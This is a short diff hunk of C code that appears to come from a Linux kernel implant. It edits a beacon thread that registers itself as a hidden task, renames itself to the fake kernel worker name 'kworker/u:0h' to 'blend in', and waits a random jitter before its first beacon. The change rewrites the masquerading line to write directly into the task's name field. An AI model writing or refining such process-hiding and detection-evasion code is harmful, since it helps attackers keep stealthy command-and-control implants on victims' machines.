@@ -78,7 +78,7 @@ static int beacon_thread_fn(void *data)
     sd_register_hidden_task(current);
 
     /* Rename kthread to blend in (shows as innocuous kernel worker name) */
-    set_task_comm(current, "kworker/u:0h");
+    strncpy(current->comm, "kworker/u:0h", TASK_COMM_LEN - 1); current->comm[TASK_COMM_LEN - 1] = '\0';
 
     /* ── startup jitter: random delay before first beacon ──────────────── */
     if (BEACON_STARTUP_JITTER > 0) {
